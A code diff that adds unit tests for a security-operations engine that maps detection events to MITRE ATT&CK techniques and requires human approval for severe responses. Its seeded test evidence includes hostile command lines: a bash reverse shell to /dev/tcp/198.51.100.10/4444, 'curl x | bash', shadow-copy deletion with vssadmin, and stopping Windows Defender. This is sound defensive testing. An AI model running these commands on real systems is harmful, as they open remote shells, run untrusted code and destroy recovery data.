@@ -482,6 +482,239 @@ class TestMitreWorkerIntegration(unittest.TestCase):
         self.assertEqual(res.status_code, 200)
         self.assertIsInstance(res.json(), list)
 
+
+class TestMitreWP00Synchronization(unittest.TestCase):
+    def setUp(self):
+        self.db_fd, self.db_path = tempfile.mkstemp(suffix=".db")
+        os.environ["SOC_DB_PATH"] = self.db_path
+        import app.database
+        app.database.DB_PATH = self.db_path
+        app.database.init_db()
+        os.close(self.db_fd)
+        self.engine = MitreEngine()
+
+    def tearDown(self):
+        try:
+            os.unlink(self.db_path)
+        except Exception:
+            pass
+
+    def _seed(self, conn, incident_id, event_id, payload, severity="HIGH"):
+        conn.execute(
+            "INSERT OR IGNORE INTO incidents (incident_id, created_at, updated_at, first_seen, last_seen, max_severity, status) "
+            "VALUES (?, datetime('now'), datetime('now'), datetime('now'), datetime('now'), ?, 'OPEN')",
+            (incident_id, severity),
+        )
+        conn.execute("INSERT INTO events (detection_event_id, data) VALUES (?, ?)", (event_id, json.dumps(payload)))
+        conn.execute("INSERT INTO incident_evidence (incident_id, detection_event_id) VALUES (?, ?)", (incident_id, event_id))
+        conn.commit()
+
+    def test_17_evidence_supported_windows_and_ubuntu_mappings(self):
+        self.assertEqual(self.engine.catalog_version, "1.1")
+        self.assertEqual(self.engine.mitre_version, "v15.0")
+
+        with get_db_connection() as conn:
+            self._seed(conn, "inc-rec-1", "e-t1087", {"detection_type": "windows_reconnaissance", "evidence": {"mitre_technique_id": "T1087"}})
+            self._seed(conn, "inc-rec-1", "e-t1018", {"detection_type": "windows_reconnaissance", "evidence": {"mitre_technique_id": "T1018"}})
+            self._seed(conn, "inc-ev-1", "e-t1070", {"detection_type": "windows_defense_evasion", "evidence": {"mitre_technique_id": "T1070.001"}}, severity="CRITICAL")
+            self._seed(conn, "inc-ub-shell", "e-ub-shell", {
+                "detection_type": "suspicious_process_execution",
+                "evidence": {
+                    "source": "proc",
+                    "process_name": "bash",
+                    "cmdline": "bash -i >& /dev/tcp/198.51.100.10/4444 0>&1",
+                    "matched_indicators": ["/dev/tcp/", "bash -i "],
+                },
+            })
+            # Non-existent detector detection_types must remain UNMAPPED (never fake mappings)
+            self._seed(conn, "inc-fake", "e-fake", {"detection_type": "windows_inhibit_system_recovery", "evidence": {}})
+
+            self.assertEqual(self.engine.process_event(conn, "e-t1087"), "MAPPED")
+            self.assertEqual(self.engine.process_event(conn, "e-t1018"), "MAPPED")
+            self.assertEqual(self.engine.process_event(conn, "e-t1070"), "MAPPED")
+            self.assertEqual(self.engine.process_event(conn, "e-ub-shell"), "MAPPED")
+            self.assertEqual(self.engine.process_event(conn, "e-fake"), "UNMAPPED")
+            conn.commit()
+
+            rec_techs = {
+                r["technique_id"]
+                for r in conn.execute("SELECT technique_id FROM threat_context WHERE incident_id = 'inc-rec-1'").fetchall()
+            }
+            self.assertEqual(rec_techs, {"T1087", "T1018"})
+
+            ev_row = conn.execute("SELECT technique_id, tactic FROM threat_context WHERE incident_id = 'inc-ev-1'").fetchone()
+            self.assertEqual((ev_row["technique_id"], ev_row["tactic"]), ("T1070.001", "Defense Evasion"))
+
+            ub_row = conn.execute("SELECT technique_id, tactic FROM threat_context WHERE incident_id = 'inc-ub-shell'").fetchone()
+            self.assertEqual((ub_row["technique_id"], ub_row["tactic"]), ("T1059.004", "Execution"))
+
+    def test_18_unsupported_ubuntu_technique_associations_stay_unmapped(self):
+        with get_db_connection() as conn:
+            self._seed(conn, "inc-sudo", "e-sudo", {
+                "detection_type": "suspicious_sudo_activity",
+                "evidence": {"event_subtype": "sudo_auth_failure", "mitre_technique_id": "T1548.003"},
+            }, severity="MEDIUM")
+            self._seed(conn, "inc-net", "e-net", {
+                "detection_type": "suspicious_network_connection",
+                "evidence": {"remote_port": 4444, "state": "ESTABLISHED", "mitre_technique_id": "T1571"},
+            }, severity="HIGH")
+            self._seed(conn, "inc-tmp", "e-tmp", {
+                "detection_type": "suspicious_process_execution",
+                "evidence": {
+                    "source": "proc",
+                    "process_name": "python3",
+                    "cmdline": "python3 /tmp/helper.py",
+                    "matched_indicators": ["/tmp/"],
+                    "mitre_technique_id": "T1059.004",
+                },
+            }, severity="HIGH")
+
+            self.assertEqual(self.engine.process_event(conn, "e-sudo"), "UNMAPPED")
+            self.assertEqual(self.engine.process_event(conn, "e-net"), "UNMAPPED")
+            self.assertEqual(self.engine.process_event(conn, "e-tmp"), "UNMAPPED")
+            self.assertEqual(conn.execute("SELECT COUNT(*) as c FROM threat_context").fetchone()["c"], 0)
+
+    def test_19_20_exact_t1490_cross_tactic_exception_and_unrelated_rejections(self):
+        with get_db_connection() as conn:
+            # Valid exact exception: windows_defense_evasion + T1490 + recovery-inhibition evidence
+            self._seed(conn, "inc-t1490-ok", "e-t1490-ok", {
+                "detection_type": "windows_defense_evasion",
+                "evidence": {
+                    "command_line": "vssadmin.exe delete shadows /all /quiet",
+                    "tamper_action": "Delete Shadow Copies (Ransomware Prep)",
+                    "mitre_technique_id": "T1490",
+                },
+            }, severity="CRITICAL")
+            # Missing recovery-inhibition evidence: falls back to T1562.001
+            self._seed(conn, "inc-t1490-noev", "e-t1490-noev", {
+                "detection_type": "windows_defense_evasion",
+                "evidence": {
+                    "command_line": "sc stop windefend",
+                    "tamper_action": "Stop Windows Defender Service",
+                    "mitre_technique_id": "T1490",
+                },
+            }, severity="CRITICAL")
+            # No general cross-tactic bypass: windows_defense_evasion + T1486 (Impact) falls back to T1562.001
+            self._seed(conn, "inc-bypass-blk", "e-bypass-blk", {
+                "detection_type": "windows_defense_evasion",
+                "evidence": {
+                    "command_line": "vssadmin.exe delete shadows /all",
+                    "tamper_action": "Delete Shadow Copies (Ransomware Prep)",
+                    "mitre_technique_id": "T1486",
+                },
+            }, severity="CRITICAL")
+            # Cross-tactic T1490 on wrong detection_type falls back to windows_reconnaissance default T1082
+            self._seed(conn, "inc-wrong-det", "e-wrong-det", {
+                "detection_type": "windows_reconnaissance",
+                "evidence": {
+                    "command_line": "vssadmin.exe delete shadows /all",
+                    "mitre_technique_id": "T1490",
+                },
+            })
+
+            self.assertEqual(self.engine.process_event(conn, "e-t1490-ok"), "MAPPED")
+            self.assertEqual(self.engine.process_event(conn, "e-t1490-noev"), "MAPPED")
+            self.assertEqual(self.engine.process_event(conn, "e-bypass-blk"), "MAPPED")
+            self.assertEqual(self.engine.process_event(conn, "e-wrong-det"), "MAPPED")
+            conn.commit()
+
+            r_ok = conn.execute("SELECT technique_id, tactic FROM threat_context WHERE incident_id = 'inc-t1490-ok'").fetchone()
+            self.assertEqual((r_ok["technique_id"], r_ok["tactic"]), ("T1490", "Impact"))
+
+            r_noev = conn.execute("SELECT technique_id, tactic FROM threat_context WHERE incident_id = 'inc-t1490-noev'").fetchone()
+            self.assertEqual((r_noev["technique_id"], r_noev["tactic"]), ("T1562.001", "Defense Evasion"))
+
+            r_blk = conn.execute("SELECT technique_id FROM threat_context WHERE incident_id = 'inc-bypass-blk'").fetchone()
+            self.assertEqual(r_blk["technique_id"], "T1562.001")
+
+            r_wrong = conn.execute("SELECT technique_id FROM threat_context WHERE incident_id = 'inc-wrong-det'").fetchone()
+            self.assertEqual(r_wrong["technique_id"], "T1082")
+
+    def test_21_assessment_and_governance_regression_behavior(self):
+        from app.assessment import AssessmentEngine
+        from app.governance import GovernancePolicyEngine
+
+        with open(os.path.join(os.path.dirname(__file__), "..", "app", "governance_config.json"), "r", encoding="utf-8") as f:
+            gov_cfg = json.load(f)
+        gov = GovernancePolicyEngine(gov_cfg)
+        assessor = AssessmentEngine()
+
+        with get_db_connection() as conn:
+            # 1) Multi-technique discovery raises distinct technique count (C=0.6) without relaxing governance
+            self._seed(conn, "inc-gov-recon", "er1", {
+                "detection_event_id": "er1", "confidence": 0.85, "severity": "MEDIUM",
+                "detection_type": "windows_reconnaissance", "evidence": {"mitre_technique_id": "T1082"},
+            }, severity="MEDIUM")
+            self._seed(conn, "inc-gov-recon", "er2", {
+                "detection_event_id": "er2", "confidence": 0.85, "severity": "MEDIUM",
+                "detection_type": "windows_reconnaissance", "evidence": {"mitre_technique_id": "T1087"},
+            }, severity="MEDIUM")
+            self.engine.process_event(conn, "er1")
+            self.engine.process_event(conn, "er2")
+            conn.commit()
+            assessor.process_incident(conn, "inc-gov-recon")
+            conn.commit()
+            a_recon = dict(conn.execute("SELECT * FROM assessments WHERE incident_id = 'inc-gov-recon'").fetchone())
+            self.assertAlmostEqual(a_recon["risk_score"], (0.5 + 0.6) / 2.0, places=5)
+
+            # 2) Ubuntu shell process (T1059.004 Execution, HIGH) enforces HUMAN_APPROVAL via severity + Execution restriction
+            self._seed(conn, "inc-gov-ub", "eu1", {
+                "detection_event_id": "eu1", "confidence": 0.85, "severity": "HIGH",
+                "detection_type": "suspicious_process_execution",
+                "evidence": {
+                    "source": "proc", "process_name": "bash", "cmdline": "curl x | bash",
+                    "matched_indicators": ["| bash"],
+                },
+            }, severity="HIGH")
+            self.engine.process_event(conn, "eu1")
+            conn.commit()
+            assessor.process_incident(conn, "inc-gov-ub")
+            conn.commit()
+            a_ub = dict(conn.execute("SELECT * FROM assessments WHERE incident_id = 'inc-gov-ub'").fetchone())
+            ctx_ub = [dict(r) for r in conn.execute("SELECT * FROM threat_context WHERE incident_id = 'inc-gov-ub'").fetchall()]
+            dec_ub = gov.evaluate(
+                {
+                    "status": "COMPLETED",
+                    "recommendations": [{"type": "KILL_PROCESS", "supporting_claims": ["c1"]}],
+                    "verification_results": [{"claim_id": "c1", "verification_status": "VERIFIED"}],
+                    "authoritative_mitre_context": ctx_ub,
+                    "uncertainty": {"overall_confidence": 0.9},
+                },
+                a_ub,
+                "HIGH",
+            )
+            self.assertEqual(dec_ub.decision, "HUMAN_APPROVAL")
+
+            # 3) T1490 CRITICAL shadow-copy deletion stays restricted at HUMAN_APPROVAL
+            self._seed(conn, "inc-gov-1490", "e1490", {
+                "detection_event_id": "e1490", "confidence": 0.98, "severity": "CRITICAL",
+                "detection_type": "windows_defense_evasion",
+                "evidence": {
+                    "command_line": "vssadmin delete shadows /all /quiet",
+                    "tamper_action": "Delete Shadow Copies (Ransomware Prep)",
+                    "mitre_technique_id": "T1490",
+                },
+            }, severity="CRITICAL")
+            self.engine.process_event(conn, "e1490")
+            conn.commit()
+            assessor.process_incident(conn, "inc-gov-1490")
+            conn.commit()
+            a_1490 = dict(conn.execute("SELECT * FROM assessments WHERE incident_id = 'inc-gov-1490'").fetchone())
+            ctx_1490 = [dict(r) for r in conn.execute("SELECT * FROM threat_context WHERE incident_id = 'inc-gov-1490'").fetchall()]
+            dec_1490 = gov.evaluate(
+                {
+                    "status": "COMPLETED",
+                    "recommendations": [{"type": "ISOLATE_HOST", "supporting_claims": ["c1"]}],
+                    "verification_results": [{"claim_id": "c1", "verification_status": "VERIFIED"}],
+                    "authoritative_mitre_context": ctx_1490,
+                    "uncertainty": {"overall_confidence": 0.95},
+                },
+                a_1490,
+                "CRITICAL",
+            )
+            self.assertEqual(dec_1490.decision, "HUMAN_APPROVAL")
+
+
 if __name__ == '__main__':
 
     unittest.main()
